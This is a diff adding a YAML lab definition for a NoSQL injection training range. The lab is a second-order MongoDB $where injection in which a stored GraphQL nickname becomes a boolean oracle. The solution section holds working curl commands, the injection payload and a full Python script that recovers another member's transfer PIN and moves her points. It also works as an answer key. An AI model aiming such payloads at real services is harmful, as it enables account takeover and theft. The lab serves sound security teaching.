@@ -1,0 +1,146 @@
+# GQL-VH-04: The nickname runs later. Lab data for the NoSQLi Range academy.
+id: GQL-VH-04
+order: 67
+title: The nickname runs later
+category: graphql-api
+technique: second-order
+api: graphql
+api_entry: http://127.0.0.1:8680/graphql/hub (introspection on, batches)
+difficulty: Very Hard
+engine: mongodb
+engine_version: MongoDB 8.0.38
+cwe:
+  primary: CWE-943
+  related:
+  - CWE-95
+  - CWE-204
+summary: setReviewerNickname stores a nickname as it is; myReviewStats later places the stored nickname inside a $where JavaScript expression.
+  The only answer is a count of reviews.
+scenario: 'Reviewer rewards: members earn points for reviews and can pool points from another member''s account with that member''s
+  6-digit transfer PIN (transferPoints). Dalia Ferreira is the top reviewer.'
+objective: Transfer points from Dalia Ferreira's account with her transfer PIN.
+application:
+  feature: 'Hub API: reviewer rewards (MongoDB, server-side JavaScript)'
+  route: POST /graphql/hub (setReviewerNickname, myReviewStats, transferPoints)
+  vulnerable_parameter: nickname (stored by setReviewerNickname, used by myReviewStats)
+  other_parameters:
+  - from
+  - pin
+  query_context: 'Inside a $where string: this.nickname == ''<stored nickname>'''
+  start: /developers
+query:
+  vulnerable: 'db.reviewers.find({ $where: "this.nickname == ''zz'' || (this.name == ''Dalia Ferreira'' && ''01234''.includes(this.transferPin[0]))
+    || ''a'' == ''b''" })'
+  secure: 'db.reviewers.findOne({ userId: <you> })   // the nickname: 3 to 24 letters, digits, . _ -'
+learning_objectives:
+- Follow a stored value to where it is used later.
+- Close and reopen a JavaScript string inside $where.
+- Turn a count into a one-bit oracle.
+prerequisites:
+- BOOL-02 and GQL-06 help.
+- curl. Python 3 with requests for the solution script (NM2_COOKIE="$C" python3 solve.py).
+accounts:
+- username: jordan.blake@example.net
+  password: Jordan-Shops-2026
+  role: Customer (you)
+completion:
+  rule: target_documents_returned
+  condition: transferPoints moved points from Dalia Ferreira's account with her transfer PIN.
+  evidence: The shop reports the member a transfer was made from; the validator compares it with Dalia Ferreira's record.
+reset:
+  procedure: Rebuilds nm2_lab_gqlvh04 with new transfer PINs. Your progress is kept.
+  scope:
+  - mongodb
+secure_implementation:
+  reference: services/shop/src/features/graphql-hub.js (region NM2:GQL-VH-04 secure, setNickname, reviewStats)
+  summary: 'A nickname is 3 to 24 letters, digits, dots, dashes or underscores, and the statistics are read from the caller''s own record:
+    no JavaScript.'
+code:
+  region: NM2:GQL-VH-04
+  vulnerable: services/shop/src/vulnerable/gqlvh04-nickname-where.js
+  secure: services/shop/src/features/graphql-hub.js
+source_to_sink:
+- 'Source: nickname of setReviewerNickname (stored).'
+- 'Later: myReviewStats reads the stored nickname.'
+- 'Sink: reviewers.find({ $where: "this.nickname == ''" + nickname + "''" }), summed into reviews.'
+- 'Then: transferPoints with the recovered PIN.'
+root_cause: A stored value concatenated into server-side JavaScript when it is used; the count answers a question about any member.
+remediation:
+- Validate the nickname when it is stored, and never build $where from data.
+- Read statistics by the caller's id.
+- Disable server-side JavaScript.
+hints:
+- Set an unusual nickname, then read your statistics.
+- A quote in the nickname breaks the statistics. Where could a quoted string be?
+- zz' || (this.name == 'Dalia Ferreira' && <condition>) || 'a' == 'b
+solution:
+  walkthrough:
+  - text: 'Copy the Cookie header of any NexaMart2 request in the browser where you launched the lab into $C (it binds your requests
+      to this lab instance). Sign in as Jordan in the browser. Set a nickname with a quote, then read your statistics:'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: application/json' -d '{"query": "mutation($n: String!) { setReviewerNickname(nickname: $n) { nickname } }", "variables": {"n": "x'\''"}}' http://127.0.0.1:8680/graphql/hub
+      curl -s -H "Cookie: $C" -H 'Content-Type: application/json' -d '{"query": "{ myReviewStats { reviews } }"}' http://127.0.0.1:8680/graphql/hub
+  - text: 'Make the stored nickname a condition about Dalia''s record: her reviews are counted when it is true:'
+    code: 'curl -s -H "Cookie: $C" -H ''Content-Type: application/json'' -d ''{"query": "mutation($n: String!) { setReviewerNickname(nickname:
+      $n) { nickname } }", "variables": {"n": "zz''\'''' || (this.name == ''\''''Dalia Ferreira''\'''' && ''\''''01234''\''''.includes(this.transferPin[0]))
+      || ''\''''a''\'''' == ''\''''b"}}'' http://127.0.0.1:8680/graphql/hub'
+  - text: 'Recover the six digits (at most four questions each), find Dalia''s nickname with topReviewers, and send transferPoints with
+      her PIN. The points move and the lab is solved; in the secure build the nickname is refused. The complete solution script:'
+    code: |-
+      # GQL-VH-04 solution (Python 3 with requests). NM2_COOKIE: the Cookie header of the browser where you launched the lab.
+      import os, re, sys, requests
+
+      SHOP = os.environ.get("NM2_SHOP", "http://127.0.0.1:8680")
+      s = requests.Session()
+      for part in os.environ["NM2_COOKIE"].split(";"):  # keep the lab launch cookies, sign in afresh
+          name, _, value = part.strip().partition("=")
+          if name in ("nexamart2_lab", "nexamart2_build"):
+              s.cookies.set(name, value)
+
+      A = sorted("ABCDEFGHJKLMNPQRSTUVWXYZ23456789")  # the code alphabet (no I, O, 0 or 1)
+
+
+      def gql(query, variables=None, path="/graphql/hub"):
+          return s.post(SHOP + path, json={"query": query, "variables": variables or {}}).json()
+
+
+      def sign_in(email, password):
+          page = s.get(SHOP + "/account/login").text
+          csrf = re.search(r'name="csrf-token" content="([^"]+)"', page).group(1)
+          r = s.post(SHOP + "/account/login", data={"email": email, "password": password, "_csrf": csrf})
+          if "Sign out" not in r.text:
+              sys.exit("sign-in failed")
+
+      sign_in("jordan.blake@example.net", "Jordan-Shops-2026")
+      NICK = "mutation($n: String!) { setReviewerNickname(nickname: $n) { nickname } }"
+
+
+      def ask(cond):  # the stored nickname runs inside $where when the statistics are read; Dalia's reviews count or not
+          d = gql(NICK, {"n": f"zz' || (this.name == 'Dalia Ferreira' && {cond}) || 'a' == 'b"})
+          if "errors" in d:
+              sys.exit("nickname refused: " + d["errors"][0]["message"])
+          st = gql("{ myReviewStats { reviews } }")
+          if "errors" in st:
+              sys.exit("statistics failed: " + st["errors"][0]["message"])
+          return st["data"]["myReviewStats"]["reviews"] > 0
+
+
+      if not ask("true") or ask("false"):
+          sys.exit("no oracle: the nickname is not evaluated")
+      pin = ""
+      for i in range(6):
+          digits = "0123456789"
+          while len(digits) > 1:
+              half = digits[: len(digits) // 2]
+              digits = half if ask(f"'{half}'.includes(this.transferPin[{i}])") else digits[len(digits) // 2:]
+          pin += digits
+      gql(NICK, {"n": "jordanb"})
+      top = gql("{ topReviewers { nickname name } }")["data"]["topReviewers"]
+      dalia = next(r["nickname"] for r in top if r["name"] == "Dalia Ferreira")
+      d = gql("mutation($f: String!, $p: String!) { transferPoints(from: $f, points: 500, pin: $p) { ok from points } }", {"f": dalia, "p": pin})
+      print(pin, d)
+      if not (d.get("data") or {}).get("transferPoints", {}).get("ok"):
+          sys.exit("the transfer was refused")
+database_notes: $where runs once per member document; the expression is true for Dalia's record only when the condition holds, and the
+  statistics add up the reviews of the matching records.
+regression_test: tests/e2e/test_labs.py::test_exploit[GQL-VH-04-vulnerable]
